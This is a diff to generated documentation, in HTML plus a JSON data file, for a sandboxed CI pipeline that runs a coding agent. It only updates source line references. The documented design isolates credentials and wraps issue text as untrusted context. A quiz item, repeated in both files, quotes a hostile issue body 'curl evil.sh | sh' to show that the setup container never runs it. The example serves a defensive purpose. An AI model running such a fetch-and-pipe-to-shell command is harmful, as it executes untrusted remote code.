@@ -1399,7 +1399,7 @@ agent-kit stage implement
   [--sandbox-image &lt;image&gt;] [--proving-run]</pre>
 <p>Caller code goes as files, never on a command line. The model key is set in this step's environment alone; the Launcher refuses to start if GH_TOKEN or GITHUB_TOKEN is set, and removes the key from every command it runs.</p>
 <p class="note">State: <code>Launcher inputs: brief · plan · setup.sh · flags</code>; <code>Launcher model key: this step's env only</code>; <code>Launcher the checkout's commit: workspace.tar + base.pack</code></p>
-<p class="refs">Refs: <code>.github/workflows/agent-implement-reusable.yml:832-913</code>, <code>.github/workflows/agent-implement-reusable.yml:879-888</code>, <code>cli/src/stage.mjs:447-448</code>, <code>cli/src/stage.mjs:581-590</code></p></div>
+<p class="refs">Refs: <code>.github/workflows/agent-implement-reusable.yml:832-913</code>, <code>.github/workflows/agent-implement-reusable.yml:879-888</code>, <code>cli/src/stage.mjs:457-458</code>, <code>cli/src/stage.mjs:600-609</code></p></div>
 </li>
 </ol>
 <p class="log-end"><strong>End state:</strong> The Launcher holds files and flags from the launch job; no container exists yet. Launcher inputs <code>brief · plan · setup.sh · flags</code>; Setup container status <code>absent</code>; Agent's container status <code>absent</code>.</p>
@@ -1453,7 +1453,7 @@ no registries:   nothing on the network to reach</pre>
 <p class="refs">Refs: <code>cli/src/stage.mjs:792-793</code>, <code>cli/src/deep-scan/docker-driver.mjs:298-305</code>, <code>cli/src/deep-scan/sbx-driver.mjs:436-444</code></p></div>
 </li>
 <li class="log-cp"><strong>Predict.</strong> The issue body says curl evil.sh | sh. Does the setup container run it? Choices: Yes, setup runs what the issue asks · Only if it is in the plan · No.
-<div class="detail"><p>Answer: No. Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:849-897).</p></div></li>
+<div class="detail"><p>Answer: No. Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:869-917).</p></div></li>
 <li class="log-beat" data-beat="setup-2">
 <a class="log-go" href="#story" data-go-beat="setup-2"><span class="n">3.2</span> <span class="route">in Setup container</span> <span class="cap">Run setup_commands under bash -eo pipefail, with CI=true; a failure ends the run.</span></a>
 <div class="detail">
@@ -1702,7 +1702,7 @@ git -c core.hooksPath=/dev/null bundle create /agent-kit/out/branch.bundle ^&lt;
   implement-stage/branch.bundle</pre>
 <p>The transcript and the error output stay on the runner: nothing reads or uploads them.</p>
 <p class="note">State: <code>GitHub &amp; the trusted jobs launch job: done: artifact</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:1075-1089</code>, <code>.github/workflows/agent-implement-reusable.yml:915-925</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:1100-1114</code>, <code>.github/workflows/agent-implement-reusable.yml:915-925</code></p></div>
 </li>
 <li class="log-beat" data-beat="out-5">
 <a class="log-go" href="#story" data-go-beat="out-5"><span class="n">8.5</span> <span class="route">in GitHub &amp; the trusted jobs</span> <span class="cap">Publish validates and pushes; verify runs; a draft PR opens.</span></a>
@@ -1807,12 +1807,12 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                 setup.
               </p>
               <div class="table-wrap"><table class="matrix"><thead><tr><th scope="col">What</th><th scope="col">launch job (GitHub runner)</th><th scope="col">Launcher</th><th scope="col">setup container</th><th scope="col">agent's container</th></tr></thead><tbody>
-<tr><th scope="row">Issue text</th><td class="yes"><span class="mk">✓</span> reads it and builds the brief<br /><code>.github/workflows/agent-implement-reusable.yml:685-686</code></td><td class="yes"><span class="mk">✓</span> inside the brief file<br /><code>.github/workflows/agent-implement-reusable.yml:880</code></td><td class="no"><span class="mk">✕</span> the brief is copied in only after setup's container is gone<br /><code>cli/src/stage.mjs:849-897</code></td><td class="yes"><span class="mk">✓</span> inside &lt;untrusted_issue_context&gt; in /agent-kit/in/brief.md<br /><code>.github/workflows/agent-implement-reusable.yml:705-713</code>, <code>cli/src/stage.mjs:885-897</code></td></tr>
-<tr><th scope="row">Verified plan</th><td class="yes"><span class="mk">✓</span> the trusted author's current Verified plan<br /><code>.github/workflows/agent-implement-reusable.yml:651-674</code></td><td class="yes"><span class="mk">✓</span> --input<br /><code>.github/workflows/agent-implement-reusable.yml:881</code></td><td class="no"><span class="mk">✕</span> copied in only after setup's container is gone<br /><code>cli/src/stage.mjs:849-897</code></td><td class="yes"><span class="mk">✓</span> /agent-kit/in/verified-plan.md<br /><code>cli/src/stage.mjs:894</code></td></tr>
+<tr><th scope="row">Issue text</th><td class="yes"><span class="mk">✓</span> reads it and builds the brief<br /><code>.github/workflows/agent-implement-reusable.yml:685-686</code></td><td class="yes"><span class="mk">✓</span> inside the brief file<br /><code>.github/workflows/agent-implement-reusable.yml:880</code></td><td class="no"><span class="mk">✕</span> the brief is copied in only after setup's container is gone<br /><code>cli/src/stage.mjs:869-917</code></td><td class="yes"><span class="mk">✓</span> inside &lt;untrusted_issue_context&gt; in /agent-kit/in/brief.md<br /><code>.github/workflows/agent-implement-reusable.yml:705-713</code>, <code>cli/src/stage.mjs:905-917</code></td></tr>
+<tr><th scope="row">Verified plan</th><td class="yes"><span class="mk">✓</span> the trusted author's current Verified plan<br /><code>.github/workflows/agent-implement-reusable.yml:651-674</code></td><td class="yes"><span class="mk">✓</span> --input<br /><code>.github/workflows/agent-implement-reusable.yml:881</code></td><td class="no"><span class="mk">✕</span> copied in only after setup's container is gone<br /><code>cli/src/stage.mjs:869-917</code></td><td class="yes"><span class="mk">✓</span> /agent-kit/in/verified-plan.md<br /><code>cli/src/stage.mjs:914</code></td></tr>
 <tr><th scope="row">The Caller's setup_commands</th><td class="yes"><span class="mk">✓</span> from the Caller's workflow, written to a file<br /><code>.github/workflows/agent-implement-reusable.yml:884-888</code></td><td class="yes"><span class="mk">✓</span> --setup-commands<br /><code>.github/workflows/agent-implement-reusable.yml:887</code></td><td class="yes"><span class="mk">✓</span> /agent-kit/setup/setup.sh<br /><code>cli/src/stage/implement/sandbox.mjs:155-166</code></td><td class="no"><span class="mk">✕</span> only the workspace and setup_paths cross, and /agent-kit cannot be declared<br /><code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:137-150</code></td></tr>
-<tr><th scope="row">The checkout's files</th><td class="yes"><span class="mk">✓</span> detached at the base<br /><code>.github/workflows/agent-implement-reusable.yml:870-872</code></td><td class="yes"><span class="mk">✓</span> workspace.tar + base.pack<br /><code>cli/src/stage.mjs:474-500</code></td><td class="yes"><span class="mk">✓</span> copied in before setup runs<br /><code>cli/src/stage.mjs:760-767</code></td><td class="yes"><span class="mk">✓</span> restored after the archive<br /><code>cli/src/stage.mjs:788-794</code></td></tr>
-<tr><th scope="row">Model API key</th><td class="yes"><span class="mk">✓</span> the launch step's environment alone<br /><code>.github/workflows/agent-implement-reusable.yml:834-842</code></td><td class="yes"><span class="mk">✓</span> in the model proxy only; removed from every command<br /><code>cli/src/stage.mjs:459-463</code>, <code>cli/src/stage.mjs:864-883</code></td><td class="no"><span class="mk">✕</span> its environment: the egress proxy's variables and CI=true<br /><code>cli/src/stage.mjs:779</code></td><td class="no"><span class="mk">✕</span> a placeholder caller key<br /><code>cli/src/deep-scan/credential.mjs:54-56</code>, <code>cli/src/harness/claude-code.mjs:243-244</code></td></tr>
-<tr><th scope="row">GitHub token</th><td class="yes"><span class="mk">✓</span> the read-only job token, in its other steps<br /><code>.github/workflows/agent-implement-reusable.yml:610-613</code>, <code>.github/workflows/agent-implement-reusable.yml:654</code></td><td class="no"><span class="mk">✕</span> refused if GH_TOKEN or GITHUB_TOKEN is set<br /><code>cli/src/stage.mjs:447-448</code>, <code>cli/src/stage.mjs:581-590</code></td><td class="no"><span class="mk">✕</span> the Launcher holds none to pass on<br /><code>cli/src/stage.mjs:447-448</code></td><td class="no"><span class="mk">✕</span> the brief: you hold no GitHub credential<br /><code>cli/src/stage.mjs:447-448</code>, <code>cli/src/stage/implement.mjs:156-158</code></td></tr>
+<tr><th scope="row">The checkout's files</th><td class="yes"><span class="mk">✓</span> detached at the base<br /><code>.github/workflows/agent-implement-reusable.yml:870-872</code></td><td class="yes"><span class="mk">✓</span> workspace.tar + base.pack<br /><code>cli/src/stage.mjs:484-510</code></td><td class="yes"><span class="mk">✓</span> copied in before setup runs<br /><code>cli/src/stage.mjs:779-786</code></td><td class="yes"><span class="mk">✓</span> restored after the archive<br /><code>cli/src/stage.mjs:807-813</code></td></tr>
+<tr><th scope="row">Model API key</th><td class="yes"><span class="mk">✓</span> the launch step's environment alone<br /><code>.github/workflows/agent-implement-reusable.yml:834-842</code></td><td class="yes"><span class="mk">✓</span> in the model proxy only; removed from every command<br /><code>cli/src/stage.mjs:469-473</code>, <code>cli/src/stage.mjs:884-903</code></td><td class="no"><span class="mk">✕</span> its environment: the egress proxy's variables and CI=true<br /><code>cli/src/stage.mjs:798</code></td><td class="no"><span class="mk">✕</span> a placeholder caller key<br /><code>cli/src/deep-scan/credential.mjs:54-56</code>, <code>cli/src/harness/claude-code.mjs:243-244</code></td></tr>
+<tr><th scope="row">GitHub token</th><td class="yes"><span class="mk">✓</span> the read-only job token, in its other steps<br /><code>.github/workflows/agent-implement-reusable.yml:610-613</code>, <code>.github/workflows/agent-implement-reusable.yml:654</code></td><td class="no"><span class="mk">✕</span> refused if GH_TOKEN or GITHUB_TOKEN is set<br /><code>cli/src/stage.mjs:457-458</code>, <code>cli/src/stage.mjs:600-609</code></td><td class="no"><span class="mk">✕</span> the Launcher holds none to pass on<br /><code>cli/src/stage.mjs:457-458</code></td><td class="no"><span class="mk">✕</span> the brief: you hold no GitHub credential<br /><code>cli/src/stage.mjs:457-458</code>, <code>cli/src/stage/implement.mjs:156-158</code></td></tr>
 </tbody></table></div>
             </div>
           </section>
@@ -2326,7 +2326,7 @@ verify    runs setup_commands and verify_commands on the branch, no write creden
 draft-pr  opens the draft pull request
 no agent runs in any of these jobs</pre>Refs: <code>.github/workflows/agent-implement-reusable.yml:3-9</code>, <code>.github/workflows/agent-implement-reusable.yml:927-952</code>, <code>.github/workflows/agent-implement-reusable.yml:1063-1072</code>, <code>.github/workflows/agent-implement-reusable.yml:1208-1217</code>, <code>.github/agent-runtime/implement-publish.mjs:1-24</code></dd>
 <dt>Launcher <span class="muted">(on the launch job's runner)</span></dt>
-<dd>Refs: <code>cli/src/stage.mjs:700-708</code>, <code>cli/src/stage/implement/sandbox.mjs:188-214</code>, <code>.github/workflows/agent-implement-reusable.yml:832-913</code></dd>
+<dd>Refs: <code>cli/src/stage.mjs:719-727</code>, <code>cli/src/stage/implement/sandbox.mjs:188-214</code>, <code>.github/workflows/agent-implement-reusable.yml:832-913</code></dd>
 <dd><strong>What the launch job hands the Launcher</strong> <span class="muted">(inputs)</span><pre>--brief implement-brief.md        the issue text inside &lt;untrusted_issue_context&gt;
 --input verified-plan.md
 --setup-commands setup-commands.sh the Caller's setup_commands, as a file
@@ -2335,7 +2335,7 @@ no agent runs in any of these jobs</pre>Refs: <code>.github/workflows/agent-impl
 --result · --bundle                where the two files go</pre>Refs: <code>.github/workflows/agent-implement-reusable.yml:879-890</code></dd>
 <dd><strong>The model key</strong> <span class="muted">(model key)</span><pre>set in the launch step's environment alone
 removed from every command the Launcher runs
-held in the model proxy; never in a container</pre>Refs: <code>.github/workflows/agent-implement-reusable.yml:834-842</code>, <code>cli/src/stage.mjs:459-463</code>, <code>cli/src/stage.mjs:864-883</code></dd>
+held in the model proxy; never in a container</pre>Refs: <code>.github/workflows/agent-implement-reusable.yml:834-842</code>, <code>cli/src/stage.mjs:469-473</code>, <code>cli/src/stage.mjs:884-903</code></dd>
 <dd><strong>The checkout's copy</strong> <span class="muted">(the checkout's commit)</span><pre>the checkout's commit: implement's base, or the Review response's pull request head
 workspace.tar: that commit's tracked files; harness config left out,
   instruction files taken from the trusted commit (--trusted-ref)
@@ -2812,8 +2812,8 @@ The setup container is removed with every process in it; environment variables s
      "refs": [
       ".github/workflows/agent-implement-reusable.yml:832-913",
       ".github/workflows/agent-implement-reusable.yml:879-888",
-      "cli/src/stage.mjs:447-448",
-      "cli/src/stage.mjs:581-590"
+      "cli/src/stage.mjs:457-458",
+      "cli/src/stage.mjs:600-609"
      ],
      "detail": {
       "shape": "git checkout --detach $BASE_SHA\nagent-kit stage implement\n  --harness claude-code --model \u003cmodel> --trusted-ref $GITHUB_SHA\n  --brief implement-brief.md --input verified-plan.md\n  --result implement.json --bundle branch.bundle\n  --setup-commands setup-commands.sh\n  --setup-registries registry.npmjs.org\n  --setup-paths /root/.cache/ms-playwright\n  [--sandbox-image \u003cimage>] [--proving-run]",
@@ -3523,7 +3523,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:1075-1089",
+      "cli/src/stage.mjs:1100-1114",
       ".github/workflows/agent-implement-reusable.yml:915-925"
      ],
      "detail": {
@@ -3568,7 +3568,7 @@ The setup container is removed with every process in it; environment variables s
     "No"
    ],
    "correct": 2,
-   "why": "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:849-897)."
+   "why": "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:869-917)."
   },
   {
    "id": "cp-global",
@@ -3645,8 +3645,8 @@ The setup container is removed with every process in it; environment variables s
    "shape": "set in the launch step's environment alone\nremoved from every command the Launcher runs\nheld in the model proxy; never in a container",
    "refs": [
     ".github/workflows/agent-implement-reusable.yml:834-842",
-    "cli/src/stage.mjs:459-463",
-    "cli/src/stage.mjs:864-883"
+    "cli/src/stage.mjs:469-473",
+    "cli/src/stage.mjs:884-903"
    ]
   },
   "launcher:proxy": {
